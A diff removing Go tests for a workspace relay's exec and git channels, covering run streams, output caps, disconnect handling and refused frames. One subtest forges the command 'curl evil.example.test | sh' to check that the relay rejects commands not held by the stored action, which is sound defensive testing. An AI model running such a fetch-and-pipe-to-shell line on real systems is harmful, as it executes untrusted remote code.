-		f.base+"/actions/"+action.ID+"/runs", f.token,
-		map[string]any{"idempotency_key": hubapi.NewID("runkey"), "workspace_id": f.workspace})
-	requireNativeStatus(t, response, http.StatusAccepted)
-	var receipt projectActionRunReceipt
-	decodeHubResponse(t, response, &receipt)
-	return receipt.RunID
-}
-
-// runRow reads a run straight from the database. The relay writes the row on
-// its own goroutines, so the row is what a test has to assert on; the frames
-// only prove what was forwarded.
-func (f *relayFixture) runRow(t *testing.T, runID string) actionRunRecord {
-	t.Helper()
-	var row postgres.ActionRun
-	if err := f.service.accessRead(t.Context(), f.project.OrganizationID, func(reader tenantstore.Reader) error {
-		var err error
-		row, err = reader.(postgres.RelayActionReader).ActionRun(t.Context(), postgres.ActionRunInput{OrganizationID: f.project.OrganizationID, ProjectID: f.project.ID, ID: runID})
-		return err
-	}); err != nil {
-		t.Fatal(err)
-	}
-	run, err := f.service.actionRunRecord(t.Context(), row, true)
-	if err != nil {
-		t.Fatalf("read run %s: %v", runID, err)
-	}
-	return run
-}
-
-// execRunFrame is a person's run on the exec channel.
-func execRunFrame(runID string, action workspacesession.Action) workspacesession.Frame {
-	payload, err := workspacesession.Encode(workspacesession.ExecRun{
-		RunID: runID, ActionID: action.ID, Command: action.Command})
-	if err != nil {
-		panic(err)
-	}
-	return workspacesession.Frame{Channel: workspacesession.ChannelExec, Type: workspacesession.TypeExecRun, Payload: payload}
-}
-
-// execOutputFrame is one span of a run's combined output.
-func execOutputFrame(stream string, output workspacesession.ExecOutput) workspacesession.Frame {
-	payload, err := workspacesession.Encode(output)
-	if err != nil {
-		panic(err)
-	}
-	return workspacesession.Frame{Channel: workspacesession.ChannelExec, Stream: stream,
-		Type: workspacesession.TypeExecOutput, Payload: payload}
-}
-
-// execExitedFrame ends a run with an exit code.
-func execExitedFrame(stream string, code int) workspacesession.Frame {
-	payload, err := workspacesession.Encode(workspacesession.ExecExited{Code: code})
-	if err != nil {
-		panic(err)
-	}
-	return workspacesession.Frame{Channel: workspacesession.ChannelExec, Stream: stream,
-		Type: workspacesession.TypeExecExited, Payload: payload}
-}
-
-func TestWorkspaceRelayRefusesExecWhenTheRunnerDoesNotServeIt(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// The default runner reports files and diff. Exec is a surface a runner
-	// has to offer, so the channel is refused rather than forwarded to a
-	// runner that cannot run anything.
-	action := f.action(t, "Run tests", "go test ./...")
-	person.send(execRunFrame(hubapi.NewID("actionrun"), action))
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeForbidden {
-		t.Fatalf("exec answered %+v, want forbidden", payload)
-	}
-}
-
-func TestWorkspaceRelayRefusesExecOnAReadOnlyWorkspace(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withReadOnlyExec)
-	f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// The runner serves exec, and the workspace is still the one a model is
-	// editing. A command writes into that worktree, so the channel is refused
-	// whatever the runner can do.
-	action := f.action(t, "Run tests", "go test ./...")
-	person.send(execRunFrame(hubapi.NewID("actionrun"), action))
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeForbidden {
-		t.Fatalf("exec on a read-only workspace answered %+v, want forbidden", payload)
-	}
-}
-
-func TestWorkspaceRelayAnswersAnUnknownExecFrameType(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// Exec defines one person-originated frame. Anything else is answered
-	// before a stream is allocated, so a client cannot spend its whole budget
-	// on typos.
-	person.send(workspacesession.Frame{Channel: workspacesession.ChannelExec, Type: "input"})
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeUnknownFrame {
-		t.Fatalf("an unknown exec type answered %+v, want unknown_frame", payload)
-	}
-	// The connection survives one bad frame, so the next legal run still
-	// reaches the runner.
-	action := f.action(t, "Run tests", "go test ./...")
-	person.send(execRunFrame(f.queuedRun(t, action), action))
-	if forwarded := runner.receive(); forwarded.Type != workspacesession.TypeExecRun {
-		t.Fatalf("the connection did not survive one bad frame: %+v", forwarded)
-	}
-}
-
-func TestWorkspaceRelayGivesEachExecRunItsOwnStream(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-
-	// Every run is its own process and its own seq space, exactly as every
-	// terminal open is its own PTY: two runs on one stream would share one
-	// sequence, and a reader could not tell whose output it was reading.
-	first := f.queuedRun(t, action)
-	second := f.queuedRun(t, action)
-	person.send(execRunFrame(first, action))
-	firstStream := runner.receive()
-	person.send(execRunFrame(second, action))
-	secondStream := runner.receive()
-	if firstStream.Stream == "" || firstStream.Stream == secondStream.Stream {
-		t.Fatalf("streams %q and %q, want two", firstStream.Stream, secondStream.Stream)
-	}
-	if firstStream.Seq != 1 || secondStream.Seq != 1 {
-		t.Fatalf("seqs = %d and %d, want each run's own space to start at 1", firstStream.Seq, secondStream.Seq)
-	}
-}
-
-func TestWorkspaceRelayRecordsAnExecRunThroughToItsExit(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	person.send(execRunFrame(run, action))
-	forwarded := runner.receive()
-	if forwarded.Type != workspacesession.TypeExecRun || forwarded.Actor == nil {
-		t.Fatalf("runner received %+v, want the run frame with the hub's actor stamp", forwarded)
-	}
-	// The row is claimed before the frame is forwarded, so a runner holding
-	// the frame is serving a run the hub has already marked running.
-	running := f.runRow(t, run)
-	if running.Status != workspacesession.RunRunning || running.StartedAt == nil || running.Revision != 2 {
-		t.Fatalf("run = %#v, want running with a start time at revision 2", running)
-	}
-
-	runner.send(execOutputFrame(forwarded.Stream, workspacesession.ExecOutput{Data: "ok\t"}))
-	if answer := person.receive(); answer.Type != workspacesession.TypeExecOutput {
-		t.Fatalf("person received %+v, want the output forwarded", answer)
-	}
-	// A command that writes binary to its stdout sends its spans encoded, and
-	// what is stored is the bytes rather than the envelope.
-	runner.send(execOutputFrame(forwarded.Stream, workspacesession.ExecOutput{
-		Data: base64.StdEncoding.EncodeToString([]byte("PASS\n")), Encoding: "base64"}))
-	person.receive()
-	runner.send(execExitedFrame(forwarded.Stream, 0))
-	person.receive()
-
-	waitFor(t, func() bool { return f.runRow(t, run).Status == workspacesession.RunSucceeded })
-	finished := f.runRow(t, run)
-	if finished.ExitCode == nil || *finished.ExitCode != 0 || finished.FinishedAt == nil {
-		t.Fatalf("run = %#v, want exit 0 and a finish time", finished)
-	}
-	if finished.Output != "ok\tPASS\n" || finished.OutputBytes != int64(len("ok\tPASS\n")) || finished.Truncated {
-		t.Fatalf("run = %#v, want the interleaved output stored whole", finished)
-	}
-	// A run that exited carries no reason: its exit code is the whole story.
-	if finished.Reason != "" {
-		t.Fatalf("run = %#v, want no reason", finished)
-	}
-	// The receipt is the output endpoint's own path, and the bytes are there.
-	body := performHubAPIRequest(t, f.service, http.MethodGet, finished.OutputArtifact, f.token, nil)
-	requireNativeStatus(t, body, http.StatusOK)
-	if body.Body.String() != "ok\tPASS\n" {
-		t.Fatalf("output = %q", body.Body.String())
-	}
-}
-
-func TestWorkspaceRelayRecordsANonZeroExitAsFailed(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	person.send(execRunFrame(run, action))
-	forwarded := runner.receive()
-	runner.send(execOutputFrame(forwarded.Stream, workspacesession.ExecOutput{Data: "FAIL\n"}))
-	person.receive()
-	runner.send(execExitedFrame(forwarded.Stream, 7))
-	person.receive()
-
-	waitFor(t, func() bool { return f.runRow(t, run).Status == workspacesession.RunFailed })
-	failed := f.runRow(t, run)
-	if failed.ExitCode == nil || *failed.ExitCode != 7 {
-		t.Fatalf("run = %#v, want exit 7", failed)
-	}
-	// The reason field is for a run whose outcome could not be established at
-	// all, which is not this one.
-	if failed.Reason != "" || failed.Output != "FAIL\n" {
-		t.Fatalf("run = %#v", failed)
-	}
-}
-
-func TestWorkspaceRelayTruncatesExecOutputAtTheCap(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	person.send(execRunFrame(run, action))
-	forwarded := runner.receive()
-	span := strings.Repeat("x", workspacesession.MaxExecOutputFrameBytes)
-	frames := workspacesession.MaxExecOutputBytes/len(span) + 2
-	for range frames {
-		runner.send(execOutputFrame(forwarded.Stream, workspacesession.ExecOutput{Data: span}))
-		answer := person.receive()
-		ack, err := workspacesession.Encode(workspacesession.AckPayload{Through: answer.Seq})
-		if err != nil {
-			t.Fatal(err)
-		}
-		// Acknowledging keeps the relay's own replay buffer from overflowing.
-		// That is a separate cap from the run's stored output, and this test is
-		// about the second one.
-		person.send(workspacesession.Frame{Channel: workspacesession.ChannelExec, Stream: forwarded.Stream,
-			Type: workspacesession.TypeAck, Payload: ack})
-	}
-	runner.send(execExitedFrame(forwarded.Stream, 0))
-
-	waitFor(t, func() bool { return workspacesession.TerminalRunStatus(f.runRow(t, run).Status) })
-	capped := f.runRow(t, run)
-	if capped.OutputBytes != workspacesession.MaxExecOutputBytes || len(capped.Output) != workspacesession.MaxExecOutputBytes {
-		t.Fatalf("stored %d bytes, want exactly %d", capped.OutputBytes, workspacesession.MaxExecOutputBytes)
-	}
-	// A reader who cannot tell a finished log from a cut one reads the cut one
-	// as finished.
-	if !capped.Truncated {
-		t.Fatalf("run = %#v, want truncated", capped)
-	}
-}
-
-func TestWorkspaceRelayFailsARunWhenThePersonDisconnects(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	person.send(execRunFrame(run, action))
-	forwarded := runner.receive()
-	runner.send(execOutputFrame(forwarded.Stream, workspacesession.ExecOutput{Data: "building\n"}))
-	output := person.receive()
-	if output.Type != workspacesession.TypeExecOutput || output.Stream != forwarded.Stream {
-		t.Fatalf("person received %+v, want the run's output before closing", output)
-	}
-	var payload workspacesession.ExecOutput
-	if err := json.Unmarshal(output.Payload, &payload); err != nil || payload.Data != "building\n" {
-		t.Fatalf("output = %+v, decode error = %v, want building output before closing", payload, err)
-	}
-
-	// A run is not parked for a resume the way its stream is: a closed tab
-	// must not leave a build that looks like it is still going.
-	_ = person.socket.Close(websocket.StatusNormalClosure, "tab closed")
-	waitFor(t, func() bool { return f.runRow(t, run).Status == workspacesession.RunFailed })
-	failed := f.runRow(t, run)
-	if failed.Reason != workspacesession.RunReasonStreamClosed || failed.ExitCode != nil {
-		t.Fatalf("run = %#v, want stream_closed and no exit code", failed)
-	}
-	// The output collected before the disconnect is kept: it is the only
-	// record of what the run had done.
-	if failed.Output != "building\n" {
-		t.Fatalf("run = %#v, want the output collected so far", failed)
-	}
-}
-
 func TestWorkspaceRelayFailsARunWhenTheWorkspaceLeaseIsLost(t *testing.T) {
 	t.Parallel()
 	f := newRelayFixture(t, withExec)
@@ -1260,290 +828,6 @@ func TestWorkspaceRelayFailsARunWhenTheWorkspaceLeaseIsLost(t *testing.T) {
 	}
 	if failed.Output != "half a build\n" {
 		t.Fatalf("run = %#v, want the output collected so far", failed)
-	}
-}
-
-func TestWorkspaceRelayFailsARunWhenTheRunnerConnectionIsReplaced(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	person.send(execRunFrame(run, action))
-	runner.receive()
-
-	// A second runner connection replaces the first, and the process serving
-	// the run was on the connection that lost the workspace. The new one was
-	// never asked for that run, so nothing will ever report its exit.
-	f.dialRunner(t)
-	waitFor(t, func() bool { return f.runRow(t, run).Status == workspacesession.RunFailed })
-	if failed := f.runRow(t, run); failed.Reason != workspacesession.RunReasonStreamClosed {
-		t.Fatalf("run = %#v, want stream_closed", failed)
-	}
-}
-
-func TestWorkspaceRelayRefusesARunFrameItMayNotStart(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withExec)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-	action := f.action(t, "Run tests", "go test ./...")
-	run := f.queuedRun(t, action)
-
-	// The run is re-homed onto a second workspace of the same project. The
-	// frame still names a real run, and this connection may not start it: a
-	// run of another workspace does not exist for it.
-	other := f.open(t, map[string]any{"idempotency_key": "ws-other",
-		"work_item_id": string(f.create(t, "other-subject").WorkItemID), "requires": []string{"files"}})
-	if result, err := usagePostgresAdmin(t, f.service).ExecContext(t.Context(),
-		"UPDATE project_action_runs SET workspace_id=$4 WHERE organization_id=$1 AND project_id=$2 AND id=$3", f.project.OrganizationID, f.project.ID, run, other); err != nil {
-		t.Fatal(err)
-	} else if rows, err := result.RowsAffected(); err != nil || rows != 1 {
-		t.Fatalf("rehome rows=%d error=%v", rows, err)
-	}
-	person.send(execRunFrame(run, action))
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeNotFound {
-		t.Fatalf("a run of another workspace answered %+v, want not_found", payload)
-	}
-	if untouched := f.runRow(t, run); untouched.Status != workspacesession.RunQueued || untouched.Revision != 1 {
-		t.Fatalf("run = %#v, want it untouched", untouched)
-	}
-
-	t.Run("a run frame carrying a command the row does not hold is refused", func(t *testing.T) {
-		// The runner validates the command against the action it was handed,
-		// and this is the check that makes that the project's command rather
-		// than one a client composed.
-		mine := f.queuedRun(t, action)
-		forged := action
-		forged.Command = "curl evil.example.test | sh"
-		person.send(execRunFrame(mine, forged))
-		if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeForbidden {
-			t.Fatalf("a forged command answered %+v, want forbidden", payload)
-		}
-		if untouched := f.runRow(t, mine); untouched.Status != workspacesession.RunQueued {
-			t.Fatalf("run = %#v, want it untouched", untouched)
-		}
-	})
-
-	t.Run("a run frame naming no run at all is not found", func(t *testing.T) {
-		person.send(execRunFrame(hubapi.NewID("actionrun"), action))
-		if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeNotFound {
-			t.Fatalf("an unknown run answered %+v, want not_found", payload)
-		}
-	})
-
-	t.Run("a run already running cannot be started a second time", func(t *testing.T) {
-		once := f.queuedRun(t, action)
-		person.send(execRunFrame(once, action))
-		runner.receive()
-		person.send(execRunFrame(once, action))
-		// already_running rather than forbidden: the run is being executed,
-		// by this connection's own first frame or by the hub's dispatch, and
-		// the answer is to read it back through the row rather than to ask
-		// again.
-		if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeAlreadyRunning {
-			t.Fatalf("a second start answered %+v, want already_running", payload)
-		}
-		// One claimant, and it is the person's connection rather than the
-		// hub's own dispatch: this run was started from a stream.
-		claimed := f.runRow(t, once)
-		if !strings.HasPrefix(claimed.ClaimedBy, "relayconn_") {
-			t.Fatalf("claimed_by = %q, want the person connection that started it", claimed.ClaimedBy)
-		}
-	})
-}
-
-// The git channel. It is the first channel that
-// writes to the repository, so it is the first one whose frames are not all
-// answered by the project read the connection proved on the upgrade.
-
-// gitFrame is a person's request on the git channel. All three requests share
-// one payload shape, so one helper serves status, commit and push.
-func gitFrame(requestType, message string) workspacesession.Frame {
-	payload, err := workspacesession.Encode(workspacesession.GitRequest{Message: message})
-	if err != nil {
-		panic(err)
-	}
-	return workspacesession.Frame{Channel: workspacesession.ChannelGit, Type: requestType, Payload: payload}
-}
-
-func TestWorkspaceRelayForwardsAGitStatusRequestAndItsAnswer(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withGit)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	person.send(gitFrame(workspacesession.TypeGitStatus, ""))
-	forwarded := runner.receive()
-	if forwarded.Channel != workspacesession.ChannelGit || forwarded.Type != workspacesession.TypeGitStatus {
-		t.Fatalf("runner received %+v", forwarded)
-	}
-	connection, index, err := workspacesession.ParseStreamID(forwarded.Stream)
-	if err != nil || index != 1 || connection == "" {
-		t.Fatalf("stream id %q: %v", forwarded.Stream, err)
-	}
-	if forwarded.Seq != 1 {
-		t.Fatalf("runner-bound seq = %d, want 1", forwarded.Seq)
-	}
-	// The actor now carries the author a commit would be made as, because the
-	// runner authors one as the acting person and a client that could name its
-	// own author could attribute a commit to anybody.
-	actor := forwarded.Actor
-	if actor == nil || actor.PrincipalID == "" || actor.Subject == "" || actor.ConnectionID != connection {
-		t.Fatalf("actor = %+v, want the hub's stamp for connection %q", actor, connection)
-	}
-	if actor.Name == "" {
-		t.Fatalf("actor = %+v, want a name for the author line", actor)
-	}
-	// This fixture's person is an operator token, which is not a person: it
-	// gets the token's name so a runner's log says which credential acted, and
-	// no email, which is what makes the runner refuse a commit from it.
-	if actor.Email != "" {
-		t.Fatalf("actor email = %q, want none for an operator token", actor.Email)
-	}
-
-	status, err := workspacesession.Encode(workspacesession.GitStatus{
-		Branch: "feat/git-channel", Remote: "origin", Upstream: true, Ahead: 1, Dirty: 2, HeadSHA: "abc123",
-	})
-	if err != nil {
-		t.Fatal(err)
-	}
-	runner.send(workspacesession.Frame{Channel: workspacesession.ChannelGit, Stream: forwarded.Stream,
-		Type: workspacesession.TypeGitStatus, Payload: status})
-	answer := person.receive()
-	if answer.Type != workspacesession.TypeGitStatus || answer.Stream != forwarded.Stream || answer.Seq != 1 {
-		t.Fatalf("person received %+v", answer)
-	}
-	var reported workspacesession.GitStatus
-	if err := json.Unmarshal(answer.Payload, &reported); err != nil {
-		t.Fatal(err)
-	}
-	if reported.Branch != "feat/git-channel" || reported.Ahead != 1 || reported.Dirty != 2 {
-		t.Fatalf("status = %+v", reported)
-	}
-}
-
-// The git channel is request/response like files, so a stream-less request
-// after the first is the same conversation continuing. A header that polls the
-// status would otherwise spend the connection's whole stream budget on the one
-// control it draws.
-func TestWorkspaceRelayReusesTheGitChannelStream(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withGit)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	first := ""
-	for round := range workspacesession.MaxStreamsPerConnection + 1 {
-		person.send(gitFrame(workspacesession.TypeGitStatus, ""))
-		forwarded := runner.receive()
-		if forwarded.Type != workspacesession.TypeGitStatus {
-			t.Fatalf("round %d answered %+v, want the status forwarded", round+1, forwarded)
-		}
-		if first == "" {
-			first = forwarded.Stream
-		}
-		if forwarded.Stream != first {
-			t.Fatalf("round %d ran on stream %q, want %q", round+1, forwarded.Stream, first)
-		}
-		if forwarded.Seq != int64(round+1) {
-			t.Fatalf("round %d had seq %d, want %d", round+1, forwarded.Seq, round+1)
-		}
-	}
-}
-
-// Every git frame the hub refuses on its own, with the proof that the refusal
-// is the hub's: the frame never reaches the runner.
-func TestWorkspaceRelayRefusesAGitFrameItMayNotForward(t *testing.T) {
-	t.Parallel()
-	for _, test := range []struct {
-		name     string
-		options  []func(*relayFixture)
-		readOnly bool
-		frame    workspacesession.Frame
-		want     string
-	}{
-		{
-			name: "commit on a read-only workspace", options: []func(*relayFixture){withGit}, readOnly: true,
-			frame: gitFrame(workspacesession.TypeGitCommit, "Commit into a running attempt"),
-			want:  workspacesession.CodeReadOnly,
-		},
-		{
-			name: "push on a read-only workspace", options: []func(*relayFixture){withGit}, readOnly: true,
-			frame: gitFrame(workspacesession.TypeGitPush, ""), want: workspacesession.CodeReadOnly,
-		},
-		{
-			// A status is a read, so a read-only workspace answers it: the
-			// header still shows the branch of the worktree the model is
-			// editing.
-			name: "status on a read-only workspace", options: []func(*relayFixture){withGit}, readOnly: true,
-			frame: gitFrame(workspacesession.TypeGitStatus, ""), want: "",
-		},
-		{
-			// The runner never reported the git capability, so the channel is
-			// refused rather than forwarded to a runner that cannot serve it.
-			name:  "status without the git capability",
-			frame: gitFrame(workspacesession.TypeGitStatus, ""), want: workspacesession.CodeForbidden,
-		},
-		{
-			name:  "commit without the git capability",
-			frame: gitFrame(workspacesession.TypeGitCommit, "Commit on a worktree that is not a repository"),
-			want:  workspacesession.CodeForbidden,
-		},
-	} {
-		t.Run(test.name, func(t *testing.T) {
-			t.Parallel()
-			f := newRelayFixture(t, test.options...)
-			if test.readOnly {
-				f.markReadOnly(t)
-			}
-			runner := f.dialRunner(t)
-			person := f.dialPerson(t)
-
-			person.send(test.frame)
-			if test.want == "" {
-				if forwarded := runner.receive(); forwarded.Type != test.frame.Type {
-					t.Fatalf("the runner received %+v, want %s forwarded", forwarded, test.frame.Type)
-				}
-				return
-			}
-			if payload := errorPayload(t, person.receive()); payload.Code != test.want {
-				t.Fatalf("the frame answered %+v, want %s", payload, test.want)
-			}
-			// A refusal the hub made is a refusal the runner never saw, so the
-			// next legal frame is the first thing on its socket. Asserting the
-			// absence any other way would be asserting on a timeout.
-			person.send(filesListFrame("."))
-			if forwarded := runner.receive(); forwarded.Type != workspacesession.TypeFilesList {
-				t.Fatalf("the runner received %+v before the files list", forwarded)
-			}
-		})
-	}
-}
-
-// A git command that ran and failed is not a refusal: the request was allowed
-// and git answered no. The person needs what git said rather than a paraphrase
-// of it, so the stderr rides through the relay intact.
-func TestWorkspaceRelayCarriesAGitFailureWithItsStderr(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withGit)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	person.send(gitFrame(workspacesession.TypeGitPush, ""))
-	forwarded := runner.receive()
-	const stderr = "! [rejected] main -> main (fetch first)\nerror: failed to push some refs\n"
-	runner.send(workspacesession.GitFailedFrame(workspacesession.ChannelGit, forwarded.Stream,
-		"The push was rejected", stderr))
-
-	payload := errorPayload(t, person.receive())
-	if payload.Code != workspacesession.CodeGitFailed {
-		t.Fatalf("the failure answered %+v, want git_failed", payload)
-	}
-	if payload.Stderr != stderr {
-		t.Fatalf("stderr = %q, want %q", payload.Stderr, stderr)
 	}
 }
 
@@ -2782,21 +2066,4 @@ func newPostgresRelayRuntimeFixture(t *testing.T, hosted bool) postgresRelayRunt
 		selectPostgresHubTestOrganization(server, "org_first")
 	}
 	return result
-}
-
-func (f *relayFixture) updateWorkspace(t *testing.T, change func(*postgres.WorkspaceUpdate)) {
-	t.Helper()
-	if err := f.service.accessWrite(t.Context(), f.project.OrganizationID, func(writer tenantstore.Writer) error {
-		owner := writer.(postgres.WorkspaceWriter)
-		row, err := owner.WorkspaceSession(t.Context(), f.project.ID, f.workspace)
-		if err != nil {
-			return err
-		}
-		arg := postgres.WorkspaceUpdate{OrganizationID: row.OrganizationID, ProjectID: row.ProjectID, ID: row.ID, ExpectedRevision: row.Revision, ExpectedRunnerID: row.RunnerID, ExpectedLeaseID: row.LeaseID, ExpectedFencingToken: row.FencingToken, State: row.State, Reason: row.Reason, RunnerID: row.RunnerID, MachineID: row.MachineID, LeaseID: row.LeaseID, FencingToken: row.FencingToken, HeadSHA: row.HeadSHA, Capabilities: row.Capabilities, Isolation: row.Isolation, Worktree: row.Worktree, MachineHostname: row.MachineHostname, WorktreePath: row.WorktreePath, ReadOnly: row.ReadOnly, OpenedAt: row.OpenedAt, LastActivityAt: row.LastActivityAt, LastHeartbeatAt: row.LastHeartbeatAt, RebindDeadline: row.RebindDeadline, UpdatedAt: f.at()}
-		change(&arg)
-		_, err = owner.UpdateWorkspaceSession(t.Context(), arg)
-		return err
-	}); err != nil {
-		t.Fatal(err)
-	}
 }
